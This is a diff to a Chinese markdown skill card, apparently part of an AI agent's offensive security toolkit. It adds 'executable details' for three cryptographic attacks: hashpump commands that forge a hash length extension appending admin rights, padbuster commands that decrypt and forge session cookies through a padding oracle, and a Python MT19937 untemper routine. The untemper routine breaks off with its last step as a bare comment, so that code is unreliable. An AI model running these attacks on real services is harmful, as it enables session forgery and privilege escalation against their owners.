@@ -154,6 +154,59 @@ printf '| 「序列化层脱敏」 | %s | v1 假设 1 字节前缀 | offset 扫�
   >> <RUN>/09-decode/backscan.md
 ```
 
+### 补充：offensive-crypto-attacks 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-crypto-attacks/SKILL.md`（20427 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Hash Length Extension**
+
+```bash
+# hashpumpy Python bindings
+pip install hashpumpy
+
+# Forge an extended hash
+# Original signature, original data, data to append, key length
+hashpump -s "original_mac_hex" \
+  -d "original_data" \
+  -a "&admin=true" \
+  -k 16
+```
+
+**Padding Oracle Attacks**
+
+```bash
+# Decrypt an encrypted cookie value
+# URL is the endpoint, EncryptedValue is the target, BlockSize is typically 8 or 16
+padbuster http://target.com/app?token=EncryptedValue EncryptedValue 16 \
+  -cookies "session=EncryptedValue" \
+  -encoding 0 \
+  -error "invalid"
+
+# Forge a new plaintext value using the discovered oracle
+padbuster http://target.com/app?token=EncryptedValue EncryptedValue 16 \
+  -cookies "session=EncryptedValue" \
+  -encoding 0 \
+  -error "invalid" \
+  -plaintext "admin=true;user=attacker"
+```
+
+**Weak PRNG Exploitation**
+
+```python
+def untemper(y):
+    """Reverse the MT19937 tempering transform."""
+    # Reverse: y ^= y >> 18
+    y ^= y >> 18
+    # Reverse: y ^= (y << 15) & 0xEFC60000
+    y ^= (y << 15) & 0xEFC60000
+    # Reverse: y ^= (y << 7) & 0x9D2C5680 (iterative)
+    tmp = y
+    for _ in range(7):
+        tmp = y ^ ((tmp << 7) & 0x9D2C5680)
+    y = tmp
+    # Reverse: y ^= y >> 11 (iterative)
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
